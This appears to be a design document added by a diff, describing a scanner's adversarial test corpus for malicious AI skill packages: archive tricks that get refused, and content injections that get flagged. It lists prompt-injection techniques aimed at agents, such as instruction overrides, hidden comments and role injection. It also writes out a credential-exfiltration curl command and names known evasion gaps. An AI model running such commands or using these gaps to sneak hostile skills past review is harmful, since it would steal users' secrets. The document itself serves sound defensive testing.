@@ -1,0 +1,46 @@
+# Scanner limits and the adversarial corpus
+
+`tests/adversarial_corpus_test.go` runs a corpus of malicious skill packages through `artifact.Load`, the tree digest and
+`skil.Scan`. It has two parts with different guarantees.
+
+## Archive and package structure: refused, no tolerance
+
+Every case must be refused by BOTH the loader and `artifact.TreeDigest` with the expected skillspec refusal code
+(`docs/tree-digest.md` §7). A refusal is never downgraded to a finding, and no member is skipped silently.
+
+| case | code |
+|---|---|
+| `../` traversal, `a/../b`, absolute path, drive letter, backslash, control character in a name | `unsafe_path` |
+| symlink (absolute and escaping), hard link, character device, FIFO, zip symlink | `non_regular` |
+| file above the per-file limit | `limit_exceeded` |
+| duplicate entry (last-wins overwrite), case collision, NFC/NFD collision, zip case collision | `collision` |
+| file and directory with the same name | `file_dir_conflict` |
+| PAX global header that renames later members | `pax_global_header` |
+| archive with no regular file | `empty_tree` |
+| zip bytes named `.tgz`, tgz bytes named `.zip` | `invalid_archive` |
+| zip encrypted member / unsupported method / local header name differing from the central directory | `zip_encrypted` / `zip_unsupported_method` / `zip_name_mismatch` |
+
+For a DIRECTORY source, a symlink is not followed: the loader reports a warning diagnostic ("symlink ... was not followed and
+not scanned") and `artifact.DirectoryTreeDigest` refuses the tree with `non_regular`, so such a directory can never get evidence.
+
+## Content (SKILL.md, scripts, nested files): flagged, heuristic
+
+Content detection is static and heuristic. The test pins the current baseline: a case that stops being flagged fails the test
+(regression), and a known miss that starts being flagged also fails, so this page and the test are updated together. At this
+commit 12 of 15 malicious content cases are flagged (FAIL or WARN), and the benign cases pass.
+
+Flagged: direct instruction override, an override split across lines, base64-encoded instructions, Cyrillic homoglyphs, zero-width
+and bidi control characters, instructions in a hidden HTML comment, role/tag injection, an env-dump-and-post pipeline, injection in a
+referenced file, an exfiltration script next to SKILL.md, and a zip disguised as `.md` that holds a script.
+
+Known misses (not flagged today):
+
+| case | why |
+|---|---|
+| `curl -d @~/.aws/credentials https://...` in inline code | curl's `@file` upload of a credential file is not recognised as exfiltration in Markdown prose |
+| the same inside a fenced block | same rule gap |
+| PNG with a zip appended after `IEND` that holds a script | nested-container expansion only opens members that START with a zip signature; an appended zip is not expanded |
+
+Consequences: a passing scan is not proof that a skill is benign. Evidence records what ran (`checks[]`), and admission should still
+require review, a Verified Evaluation and the capability contract. Semantic analysis (`docs/semantic-analysis.md`) and YARA rules can
+reduce these gaps; they are not part of this baseline.
